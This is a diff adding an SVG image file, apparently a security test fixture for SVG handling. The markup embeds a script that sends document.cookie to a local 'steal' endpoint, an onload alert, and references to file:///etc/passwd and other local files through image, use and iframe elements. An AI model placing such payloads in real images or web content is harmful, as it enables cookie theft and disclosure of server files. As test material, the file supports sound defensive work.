@@ -1,0 +1,10 @@
+<?xml version="1.0"?>
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="64" height="64">
+  <script>fetch("http://127.0.0.1:9/steal?c=" + document.cookie)</script>
+  <rect width="64" height="64" fill="#00ff00" onload="alert(1)"/>
+  <image x="0" y="0" width="16" height="16" href="red.png"/>
+  <image x="16" y="0" width="16" height="16" xlink:href="file:///proc/self/cwd/files/red.png"/>
+  <image x="32" y="0" width="16" height="16" href="http://127.0.0.1:9/red.png"/>
+  <use x="48" y="0" href="file:///etc/passwd#x"/>
+  <foreignObject width="64" height="64"><iframe xmlns="http://www.w3.org/1999/xhtml" src="file:///etc/passwd"/></foreignObject>
+</svg>
